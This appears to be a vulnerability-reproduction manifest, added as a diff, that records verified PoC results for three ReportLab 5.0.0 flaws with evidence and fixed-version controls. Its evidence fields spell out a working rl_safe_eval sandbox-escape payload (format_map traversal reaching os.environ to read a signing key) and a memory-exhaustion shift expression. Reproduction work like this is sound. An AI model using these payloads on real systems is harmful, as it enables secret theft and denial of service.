@@ -1,0 +1,58 @@
+{
+  "schema": 1,
+  "software": "reportlab",
+  "version": "5.0.0",
+  "image": {
+    "tag": "reportlab:5.0.0",
+    "digest": "sha256:f455c722381eb332b844974aa334152bee319128ada52f25ee2b488d1c960c27",
+    "role": "repro",
+    "tar_sha256": "f6f68199015761cd6c79900c1afdd47b5bb277f669074e794e34e6bcfe9ecaa5",
+    "tar_bytes": 218847744
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-157026",
+      "title": "ReportLab before 5.1.0: rl_safe_eval/rl_safe_exec sandbox escape via str.format / str.format_map replacement fields (CWE-184)",
+      "verdict": "PASS",
+      "evidence": "reportlab 5.0.0 ReportStudio /api/report: direct toColor.__class__.__init__.__globals__ blocked (HTTP 400 BadCode invalid attribute) but format_map payload \"{x.__class__.__init__.__globals__[rl_safe_eval].__class__.__init__.__globals__[os].environ[REPORT_SIGNING_KEY]}\".format_map({\"x\": toColor}) and class-level str.format(...) both returned value='rsign_2026_4f9a2c7e1b8d5063|RV-21aaa6402397dafaa6a88612' via rl_safe_eval, and the same payload through rl_safe_exec script returned result='rsign_2026_4f9a2c7e1b8d5063' (run nonce bound in payload/value); fixed 5.1.0 rejected both with HTTP 400 'BadCode: <class 'str'>.format_map/format is not implemented' while normal expressions (value 3, toColor('red')) stayed identical; toColor rl_safe_eval color_expr branch raised KeyError '_re_css' in both versions (dead branch upstream)",
+      "poc": "poc/cve-2026-157026.py",
+      "report": "REPORT-CVE-2026-157026.md",
+      "verified_on": "sha256:f455c722381eb332b844974aa334152bee319128ada52f25ee2b488d1c960c27",
+      "verified_at": "2026-12-22T20:06:02Z",
+      "nonce": "RV-21aaa6402397dafaa6a88612",
+      "pcap": "evidence/CVE-2026-157026.pcap",
+      "pcap_sha256": "d66b32a58205fb508834b7332a0ccc9473eeb0b6bf1ff75e5a6a92d75aa39371",
+      "pcap_packets": 96
+    },
+    {
+      "id": "CVE-2026-149215",
+      "title": "ReportLab before 5.1.3: rl_safe_eval unbounded shift operators / integer multiplication allow excessive memory allocation (CWE-400)",
+      "verdict": "PASS",
+      "evidence": "reportlab 5.0.0 ReportStudio /api/report expression \"(1 << 100000000) + len(\"RV-1bd8f5af2f6867028729a68b\")\": HTTP 200, eval returned a {type:int, bit_length:100000001} integer (~12.5 MB) and the service process RSS grew from baseline 32916 KB to peak 60936 KB (+28020 KB); same request on fixed 5.1.3 returned HTTP 400 'BadCode: 1<<100000000 invalid or too large' and 1<<101 is also rejected while 1<<100 still works; target control: string multiplication 'a'*100000000 was already guarded (HTTP 400 BadCode excessive length), only shift/int was unbounded; reportlab 5.1.0 instance still accepted the shift (fix landed in 5.1.3)",
+      "poc": "poc/cve-2026-149215.py",
+      "report": "REPORT-CVE-2026-149215.md",
+      "discovered_from": "CVE-2026-157026",
+      "verified_on": "sha256:f455c722381eb332b844974aa334152bee319128ada52f25ee2b488d1c960c27",
+      "verified_at": "2026-12-22T20:07:00Z",
+      "nonce": "RV-1bd8f5af2f6867028729a68b",
+      "pcap": "evidence/CVE-2026-149215.pcap",
+      "pcap_sha256": "57c614083066bf6978971f5597af0b6f3fd405b20e3c6e1c00944967b91a0346",
+      "pcap_packets": 46
+    },
+    {
+      "id": "CVE-2026-149218",
+      "title": "ReportLab before 5.1.3: default encryptionStrength=40 (40-bit RC4) produces weak PDF encryption (CWE-326)",
+      "verdict": "PASS",
+      "evidence": "reportlab 5.0.0 ReportStudio POST /api/report {password:...} (title 'signed-report-RV-3d1fe0e0e7069fb9ddbf9cbb'): generated PDF uses /Filter /Standard /V 1 /R 2 (RC4, 40-bit key, /Length omitted = 40 per PDF spec) per the parsed /Encrypt dictionary raw='<< /Filter /Standard /O <9ECB603F7F49728DE69FB108E3F4041FAAA3DE905CD81E1371F2EA79930BC85C> /P -4 /R 2 /U <D3604A30CB89F6A4E77CA30402858164E21CEE9D5FE020283F747F339BF2A909> /V 1 >>'; fixed 5.1.3 control with the same request returned /Length 128 /R 3 /V 2 (128-bit RC4); unencrypted reports on both are unchanged and the password is not echoed; reportlab 5.1.0 also defaults to 40-bit (fix landed in 5.1.3)",
+      "poc": "poc/cve-2026-149218.py",
+      "report": "REPORT-CVE-2026-149218.md",
+      "discovered_from": "CVE-2026-157026",
+      "verified_on": "sha256:f455c722381eb332b844974aa334152bee319128ada52f25ee2b488d1c960c27",
+      "verified_at": "2026-12-22T20:07:05Z",
+      "nonce": "RV-3d1fe0e0e7069fb9ddbf9cbb",
+      "pcap": "evidence/CVE-2026-149218.pcap",
+      "pcap_sha256": "baccae966e043b55cc48556fe5343ba6a58370e9cf2ef6f8067935f81a8f4a08",
+      "pcap_packets": 36
+    }
+  ]
+}
